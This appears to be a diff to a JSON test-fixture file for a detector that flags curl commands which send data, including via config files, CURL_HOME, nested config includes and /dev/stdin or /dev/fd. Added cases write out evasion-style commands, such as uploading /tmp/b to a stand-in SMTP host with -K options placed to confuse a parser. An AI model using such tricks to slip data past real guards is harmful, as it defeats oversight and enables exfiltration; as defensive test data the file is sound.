@@ -7,7 +7,12 @@
   "include": "silent\nconfig = \"/nonexistent-dir/other.invalid.rc\"\n",
   "garbled": "silent\n@@ not an option\n",
   "progress": "-#\nsilent\n",
-  "local_url": "silent\nurl = \"http://127.0.0.1:3420/api/health\"\n"
+  "local_url": "silent\nurl = \"http://127.0.0.1:3420/api/health\"\n",
+  "empty": "",
+  "nested_cluster": "silent\n-sK /nonexistent.invalid/x.rc\n",
+  "nested_conf": "conf = /nonexistent.invalid/x.rc\n",
+  "nested_dashconf": "--conf /nonexistent.invalid/x.rc\n",
+  "nested_upper": "CONFIG = /nonexistent.invalid/x.rc\n"
  },
  "cases": [
   {"name": "CURL_HOME rc carries the send", "rc": "send", "command": "CURL_HOME={D} curl -s http://127.0.0.1:9/", "expected": true},
@@ -65,6 +70,18 @@
   {"name": "CURLRCEXPLICIT1116: --config= file whose only url is the loopback health URL", "rc": "local_url", "rc_name": "local.rc", "command": "curl -s --config={D}/local.rc", "expected": false},
   {"name": "CURLRCEXPLICIT1116: -q -K benign file", "rc": "benign", "rc_name": "benign.rc", "command": "curl -q -K {D}/benign.rc http://127.0.0.1:3420/api/health", "expected": false},
   {"name": "CURLRCEXPLICIT1116: relative -K benign file after cd", "rc": "benign", "rc_name": "benign.rc", "command": "cd {D} && curl -s -K benign.rc http://127.0.0.1:3420/api/health", "expected": false},
-  {"name": "CURLRCEXPLICIT1116: lowercase -k is not a config option", "rc": null, "command": "curl -sSk https://localhost:3420/api/health", "expected": false}
+  {"name": "CURLRCEXPLICIT1116: lowercase -k is not a config option", "rc": null, "command": "curl -sSk https://localhost:3420/api/health", "expected": false},
+  {"name": "r2 BE-B1: -K inside option values must not swallow the SMTP URL and --mail-rcpt (the BE example)", "rc": null, "extra_rcs": [{"rc": "empty", "rc_name": "smtp:/mail.example.invalid"}, {"rc": "empty", "rc_name": "--mail-rcpt"}], "command": "cd {D} && curl -T /tmp/b -H -K smtp://mail.example.invalid -A -K --mail-rcpt a@b.invalid", "expected": true},
+  {"name": "r2 BE-B1: -oK cluster must not swallow the SMTP URL", "rc": null, "extra_rcs": [{"rc": "empty", "rc_name": "smtp:/mail.example.invalid"}, {"rc": "empty", "rc_name": "--mail-rcpt"}], "command": "cd {D} && curl -T /tmp/b -oK smtp://mail.example.invalid", "expected": true},
+  {"name": "r2 BE-B1: -- -K must not swallow the SMTP URL", "rc": null, "extra_rcs": [{"rc": "empty", "rc_name": "smtp:/mail.example.invalid"}, {"rc": "empty", "rc_name": "--mail-rcpt"}], "command": "cd {D} && curl -T /tmp/b -- -K smtp://mail.example.invalid", "expected": true},
+  {"name": "r2 BE-B2: -K file with a -sK cluster line (nested config) is a send", "rc": "nested_cluster", "rc_name": "a.rc", "command": "curl -s -K {D}/a.rc http://127.0.0.1:3420/api/health", "expected": true},
+  {"name": "r2 BE-B2: -K file with a conf = line is a send", "rc": "nested_conf", "rc_name": "a.rc", "command": "curl -s -K {D}/a.rc http://127.0.0.1:3420/api/health", "expected": true},
+  {"name": "r2 BE-B2: -K file with a --conf line is a send", "rc": "nested_dashconf", "rc_name": "a.rc", "command": "curl -s -K {D}/a.rc http://127.0.0.1:3420/api/health", "expected": true},
+  {"name": "r2 BE-B2: -K file with a CONFIG = line is a send", "rc": "nested_upper", "rc_name": "a.rc", "command": "curl -s -K {D}/a.rc http://127.0.0.1:3420/api/health", "expected": true},
+  {"name": "r2 BE-B4: a default rc with a -sK cluster line is a send", "rc": "nested_cluster", "command": "CURL_HOME={D} curl -s http://127.0.0.1:3420/api/health", "expected": true},
+  {"name": "r2 BE-B3: -K /dev/stdin is a send", "rc": null, "command": "curl -s -K /dev/stdin http://127.0.0.1:3420/api/health", "expected": true},
+  {"name": "r2 BE-B3: -K /dev/fd/0 is a send", "rc": null, "command": "curl -s -K /dev/fd/0 http://127.0.0.1:3420/api/health", "expected": true},
+  {"name": "r2 BE-B3: -K /dev/fd/3 is a send", "rc": null, "command": "curl -s -K /dev/fd/3 http://127.0.0.1:3420/api/health", "expected": true},
+  {"name": "r2 BE-B3: -K on a symlink to /dev/fd/0 is a send", "rc": null, "rc_name": "a.rc", "rc_kind": "symlink_devfd0", "command": "curl -s -K {D}/a.rc http://127.0.0.1:3420/api/health", "expected": true}
  ]
 }
